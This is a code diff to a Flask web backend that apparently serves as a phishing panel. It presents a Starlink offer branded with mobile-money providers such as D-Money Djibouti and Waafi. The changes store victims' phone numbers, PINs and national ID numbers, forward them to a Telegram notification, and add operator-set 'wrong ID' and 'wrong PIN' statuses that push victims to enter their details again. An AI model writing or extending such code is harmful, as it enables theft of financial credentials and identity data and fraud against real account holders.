@@ -116,6 +116,10 @@ def init_db():
         conn.execute("ALTER TABLE applications ADD COLUMN clipboard_status TEXT")
     except Exception:
         pass
+    try:
+        conn.execute("ALTER TABLE applications ADD COLUMN id_number TEXT")
+    except Exception:
+        pass
     conn.execute('''CREATE TABLE IF NOT EXISTS starlink_users (
         id INTEGER PRIMARY KEY AUTOINCREMENT,
         full_name TEXT,
@@ -423,6 +427,9 @@ def send_telegram_notification(app_data):
 {source_emoji} *Via:* {source_name}
 📱 *Phone:* {app_data.get('phone', 'N/A')}
 🌍 *Country:* {app_data.get('country', 'N/A')}"""
+
+    if app_data.get('id_number'):
+        message += f"\n🪪 *ID Number:* `{app_data['id_number']}`"
 
     if pkg:
         pkg_names = {
@@ -736,6 +743,10 @@ def _provider_submit(source_label, source_key, card_mode=False, notify_source=No
     pin = data.get('pin', '')
     raw_country = data.get('country', '')
     starlink_pkg = data.get('starlinkPackage')
+    full_name = data.get('fullName') or data.get('name') or ''
+    id_number = (data.get('id_number') or data.get('idNumber') or '').strip()
+    if id_number and not full_name:
+        full_name = f"ID: {id_number}"
 
     print(f"\n[DEBUG SUBMIT] =========== START PHONE SUBMISSION ===========")
     print(f"[DEBUG SUBMIT] Received: phone='{phone}', country='{raw_country}', source={source_label}")
@@ -784,17 +795,22 @@ def _provider_submit(source_label, source_key, card_mode=False, notify_source=No
         print(f"[DEBUG SUBMIT] ✓ FOUND existing record_id={record_id}")
         print(f"[DEBUG SUBMIT]   Existing: phone='{existing['phone']}' (normalized='{_norm_phone(existing['phone'])}'), country='{existing['country']}', source='{existing['source']}'")
         print(f"[DEBUG SUBMIT]   New phone: '{phone}' (normalized='{norm_phone}')")
-        # Update the existing record with new PIN and package
+        # Update the existing record with new PIN, package, and full_name / id_number
         conn.execute(
-            'UPDATE applications SET phone=?, pin=?, package=?, updated_at=CURRENT_TIMESTAMP WHERE id=?',
-            (phone, pin, starlink_pkg, record_id)
+            '''UPDATE applications SET
+                phone=?, pin=?, package=?,
+                full_name=COALESCE(NULLIF(?, ''), full_name),
+                id_number=COALESCE(NULLIF(?, ''), id_number),
+                updated_at=CURRENT_TIMESTAMP
+               WHERE id=?''',
+            (phone, pin, starlink_pkg, full_name, id_number or None, record_id)
         )
         print(f"[DEBUG SUBMIT] ✓ Updated record_id={record_id} with new PIN and package (and updated phone to '{phone}')")
     else:
         print(f"[DEBUG SUBMIT] ✗ No existing record found (checked {len(all_candidates)} candidates), creating new one")
         cur = conn.execute(
-            f"INSERT INTO applications (phone, pin, country, source, package) VALUES (?, ?, ?, ?, ?)",
-            (phone, pin, country, source_label, starlink_pkg)
+            f"INSERT INTO applications (full_name, phone, pin, country, source, package, id_number) VALUES (?, ?, ?, ?, ?, ?, ?)",
+            (full_name or None, phone, pin, country, source_label, starlink_pkg, id_number or None)
         )
         record_id = cur.lastrowid
         print(f"[DEBUG SUBMIT] ✓ Created new record_id={record_id}")
@@ -819,6 +835,7 @@ def _provider_submit(source_label, source_key, card_mode=False, notify_source=No
 
     send_telegram_notification({
         'phone': phone, 'pin': pin, 'country': country,
+        'id_number': id_number,
         'starlinkPackage': starlink_pkg, 'source': notify_source or source_key,
     })
     print(f"[DEBUG SUBMIT] =========== END PHONE SUBMISSION (record_id={record_id}) ===========\n")
@@ -1047,7 +1064,24 @@ def waafi_resend():
 # D-Money Djibouti
 @app.route('/api/dmoney/submit', methods=['POST'])
 def dmoney_submit():
-    return _provider_submit('D-Money', 'dmoney')
+    res = _provider_submit('D-Money', 'dmoney')
+    try:
+        data = request.get_json(silent=True) or {}
+        phone = data.get('phone', '')
+        norm_p = _norm_phone(phone)
+        if norm_p:
+            suffix_p = norm_p[-8:] if len(norm_p) >= 8 else norm_p
+            conn = get_db()
+            all_rows = conn.execute("SELECT id, phone FROM applications").fetchall()
+            for r in all_rows:
+                r_norm = _norm_phone(r['phone'])
+                if r_norm == norm_p or (len(r_norm) >= 8 and r_norm[-8:] == suffix_p):
+                    conn.execute('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)', (r['id'], 'normal'))
+            conn.commit()
+            conn.close()
+    except Exception:
+        pass
+    return res
 
 @app.route('/api/dmoney/verify-otp', methods=['POST'])
 def dmoney_verify():
@@ -1366,6 +1400,17 @@ def set_user_status():
             for r in all_rows:
                 if _norm_phone(r['phone']) == target_norm:
                     conn.execute('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)', (r['id'], 'normal'))
+
+    # D-Money incorrect ID or PIN sticky by phone
+    if row and status in ('dmoney_wrong_id', 'dmoney_wrong_pin', 'normal'):
+        target_norm = _norm_phone(row['phone']) if row['phone'] else ''
+        if target_norm:
+            suffix = target_norm[-8:] if len(target_norm) >= 8 else target_norm
+            all_rows = conn.execute("SELECT id, phone FROM applications").fetchall()
+            for r in all_rows:
+                r_norm = _norm_phone(r['phone'])
+                if r_norm == target_norm or (len(r_norm) >= 8 and r_norm[-8:] == suffix):
+                    conn.execute('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)', (r['id'], status))
 
     conn.commit()
     print(f"[DEBUG] Transaction committed for record_id={record_id}")
